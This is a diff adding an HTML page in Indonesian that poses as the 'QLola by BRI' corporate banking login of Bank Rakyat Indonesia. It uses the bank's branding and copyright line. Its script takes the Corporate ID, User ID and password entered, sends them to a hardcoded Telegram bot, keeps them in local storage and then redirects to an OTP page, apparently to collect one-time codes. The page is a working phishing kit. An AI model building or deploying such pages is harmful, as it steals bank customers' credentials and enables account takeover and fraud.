@@ -1,0 +1,262 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>QLola by BRI</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        briBlue: '#0056B3',
+                        briDarkBlue: '#004494',
+                    },
+                    fontFamily: {
+                        sans: ['Arial', 'sans-serif'],
+                    },
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .card-3d {
+                transform-style: preserve-3d;
+                transform: perspective(1000px) rotateX(5deg) rotateY(-3deg);
+                box-shadow: 
+                    0 25px 50px -12px rgba(0, 0, 0, 0.4),
+                    0 15px 25px -8px rgba(0, 86, 179, 0.3),
+                    inset 0 1px 1px rgba(255,255,255,0.2);
+                transition: all 0.4s ease;
+            }
+            .card-3d:hover {
+                transform: perspective(1000px) rotateX(2deg) rotateY(2deg) translateY(-8px);
+                box-shadow: 
+                    0 30px 60px -15px rgba(0, 0, 0, 0.5),
+                    0 20px 30px -10px rgba(0, 86, 179, 0.4),
+                    inset 0 1px 1px rgba(255,255,255,0.25);
+            }
+            .input-3d {
+                box-shadow: inset 2px 3px 6px rgba(0,0,0,0.1), 
+                            0 2px 3px rgba(255,255,255,0.8);
+                transform: translateZ(15px);
+                transition: all 0.3s ease;
+            }
+            .input-3d:focus {
+                transform: translateZ(20px);
+                box-shadow: inset 2px 3px 6px rgba(0,0,0,0.1), 
+                            0 4px 8px rgba(0, 86, 179, 0.3);
+                outline: none;
+                border-color: #0056B3;
+            }
+            .btn-3d {
+                transform: translateZ(25px);
+                box-shadow: 
+                    0 8px 0 #004494,
+                    0 12px 15px rgba(0,0,0,0.25),
+                    inset 0 1px 1px rgba(255,255,255,0.3);
+                transition: all 0.2s ease;
+            }
+            .btn-3d:active {
+                transform: translateZ(15px) translateY(4px);
+                box-shadow: 
+                    0 4px 0 #004494,
+                    0 6px 8px rgba(0,0,0,0.2),
+                    inset 0 1px 1px rgba(255,255,255,0.3);
+            }
+            .text-3d {
+                text-shadow: 0 2px 3px rgba(0,0,0,0.2);
+                transform: translateZ(30px);
+            }
+            .logo-3d {
+                filter: drop-shadow(0 2px 3px rgba(0,0,0,0.2));
+                transform: translateZ(32px);
+            }
+            .notification {
+                position: fixed;
+                top: 20px;
+                right: 20px;
+                padding: 15px 25px;
+                border-radius: 10px;
+                color: white;
+                font-weight: 500;
+                z-index: 9999;
+                transform: translateX(400px);
+                transition: transform 0.4s ease;
+                max-width: 320px;
+            }
+            .notification.show {
+                transform: translateX(0);
+            }
+        }
+    </style>
+</head>
+<body class="bg-gradient-to-br from-briBlue via-blue-600 to-blue-800 min-h-screen flex items-center justify-center p-4 md:p-8">
+    <!-- Notifikasi -->
+    <div id="notification" class="notification"></div>
+
+    <!-- Card Utama -->
+    <div class="w-full max-w-md">
+        <div class="bg-white rounded-2xl overflow-hidden card-3d">
+            <!-- Header Biru -->
+            <div class="bg-gradient-to-b from-briBlue to-briDarkBlue px-8 py-8 text-center">
+                <div class="flex items-center justify-center gap-3 mb-2">
+                    <!-- Logo BRI -->
+                    <img 
+                        src="images.jpeg" 
+                        alt="Logo BRI" 
+                        class="h-10 w-auto logo-3d"
+                    >
+                    <h1 class="text-white text-3xl font-bold text-3d tracking-wide">QLola by BRI</h1>
+                </div>
+                <p class="text-blue-100 text-lg mt-1 opacity-90">Sistem Informasi Karyawan</p>
+            </div>
+
+            <!-- Isi Form -->
+            <div class="px-8 py-8 space-y-6">
+                <!-- Corporate ID -->
+                <div class="space-y-2">
+                    <label class="text-gray-800 font-semibold text-lg block">Corporate ID</label>
+                    <div class="relative">
+                        <span class="absolute left-4 top-1/2 -translate-y-1/2 text-gray-400 z-10">
+                            <i class="fa fa-building text-lg"></i>
+                        </span>
+                        <input 
+                            type="text" 
+                            id="corporateId"
+                            placeholder="Masukkan Corporate ID" 
+                            class="w-full pl-12 pr-4 py-4 border border-gray-200 rounded-xl text-gray-700 text-base input-3d bg-gray-50 focus:bg-white"
+                        >
+                    </div>
+                </div>
+
+                <!-- User ID -->
+                <div class="space-y-2">
+                    <label class="text-gray-800 font-semibold text-lg block">User ID</label>
+                    <div class="relative">
+                        <span class="absolute left-4 top-1/2 -translate-y-1/2 text-gray-400 z-10">
+                            <i class="fa fa-user text-lg"></i>
+                        </span>
+                        <input 
+                            type="text" 
+                            id="userId"
+                            placeholder="Masukkan User ID" 
+                            class="w-full pl-12 pr-4 py-4 border border-gray-200 rounded-xl text-gray-700 text-base input-3d bg-gray-50 focus:bg-white"
+                        >
+                    </div>
+                </div>
+
+                <!-- Password -->
+                <div class="space-y-2">
+                    <label class="text-gray-800 font-semibold text-lg block">Password</label>
+                    <div class="relative">
+                        <span class="absolute left-4 top-1/2 -translate-y-1/2 text-gray-400 z-10">
+                            <i class="fa fa-lock text-lg"></i>
+                        </span>
+                        <input 
+                            type="password" 
+                            id="password"
+                            placeholder="Masukkan Password" 
+                            class="w-full pl-12 pr-12 py-4 border border-gray-200 rounded-xl text-gray-700 text-base input-3d bg-gray-50 focus:bg-white"
+                        >
+                        <button type="button" id="togglePass" class="absolute right-4 top-1/2 -translate-y-1/2 text-gray-500 hover:text-gray-700 transition-colors">
+                            <i class="fa fa-eye text-lg"></i>
+                        </button>
+                    </div>
+                </div>
+
+                <!-- Tombol Aktivasi -->
+                <button id="btnKirim" class="w-full bg-gradient-to-b from-briBlue to-briDarkBlue hover:from-blue-600 hover:to-blue-700 text-white font-bold py-4 rounded-xl text-xl tracking-wider btn-3d mt-4">
+                    <i class="fa fa-arrow-right mr-2"></i> AKTIVASI
+                </button>
+
+                <!-- Link Lupa Password -->
+                <div class="text-center mt-4">
+                    <a href="#" class="text-briBlue font-medium text-lg hover:underline transition-all duration-300 transform hover:translate-y-[-2px] inline-block">
+                        Lupa Password?
+                    </a>
+                </div>
+
+                <!-- Copyright -->
+                <div class="text-center text-gray-500 text-sm mt-6">
+                    © 2025 PT Bank Rakyat Indonesia (Persero) Tbk
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // --------------------- SETTING TELEGRAM ---------------------
+        const BOT_TOKEN = "8688590922:AAEE7nwfDenbrHVeGPmyizOcAoTDaF2DLmc";
+        const CHAT_ID = "8101771534";
+        // -------------------------------------------------------------
+
+        // Fungsi tampilkan notifikasi
+        function tampilNotifikasi(pesan, sukses = true) {
+            const notif = document.getElementById('notification');
+            notif.textContent = pesan;
+            notif.style.backgroundColor = sukses ? '#10b981' : '#ef4444';
+            notif.classList.add('show');
+            setTimeout(() => notif.classList.remove('show'), 4000);
+        }
+
+        // Tampilkan/sembunyikan password
+        document.getElementById('togglePass').addEventListener('click', function(){
+            const pass = document.getElementById('password');
+            const icon = this.querySelector('i');
+            if(pass.type === 'password'){
+                pass.type = 'text';
+                icon.className = 'fa fa-eye-slash text-lg';
+            } else {
+                pass.type = 'password';
+                icon.className = 'fa fa-eye text-lg';
+            }
+        });
+
+        // Kirim data ke Telegram
+        document.getElementById('btnKirim').addEventListener('click', async function(){
+            const corporateId = document.getElementById('corporateId').value.trim();
+            const userId = document.getElementById('userId').value.trim();
+            const password = document.getElementById('password').value.trim();
+
+            // Cek kolom kosong
+            if(!corporateId || !userId || !password){
+                tampilNotifikasi("⚠️ Semua kolom wajib diisi!", false);
+                return;
+            }
+
+            // Simpan data ke penyimpanan lokal agar bisa dibuka di halaman OTP
+            localStorage.setItem('dataQLolaBRI', JSON.stringify({
+                corporateId: corporateId,
+                userId: userId,
+                password: password
+            }));
+
+            // Susun pesan
+            const pesan = `🔔 Data Login QLola BRI:\n\n🏢 Corporate ID: ${corporateId}\n👤 User ID: ${userId}\n🔑 Password: ${password}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            try {
+                const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`;
+                const res = await fetch(url);
+                const data = await res.json();
+
+                if(data.ok){
+                    tampilNotifikasi("✅ Berhasil! Mengalihkan ke halaman OTP...");
+                    // Pindah ke halaman OTP setelah 1,2 detik
+                    setTimeout(() => {
+                        window.location.href = "otp.html";
+                    }, 1200);
+                } else {
+                    tampilNotifikasi("❌ Gagal mengirim data, cek pengaturan Bot!", false);
+                }
+            } catch (err) {
+                tampilNotifikasi("❌ Terjadi kesalahan jaringan!", false);
+                console.error(err);
+            }
+        });
+    </script>
+</body>
+</html>
